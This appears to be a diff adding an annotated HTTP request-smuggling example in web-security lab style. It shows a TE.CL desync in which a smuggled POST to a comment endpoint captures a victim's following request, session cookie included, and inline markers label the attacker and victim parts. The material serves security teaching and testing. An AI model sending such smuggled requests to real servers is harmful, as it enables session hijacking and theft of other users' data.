@@ -1,0 +1,19 @@
+{[!!!attacker!!!]GET / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked[!!!visible - override CL!!!]
+Content-Length: 203[!!!hidden - overidden by TE!!!]
+
+0
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]POST /post/comment HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 120[!!!visible - no TE!!!]
+Cookie: session=BOe1lFDosZ9lk7NLUpWcG8mjiwbeNZAO
+
+postId=2&comment=[!!!victim!!!]GET / HTTP/1.1
+Host: vulnerable-website.com
+Cookie: session=jJNLJs2RKpbg9EQ7iWrcfzwaTvMw81Rj
+Some-Ot}[!!!response 2 here!!!]{[!!!invalid request, discard!!!]her-Header: blah
+
+}{
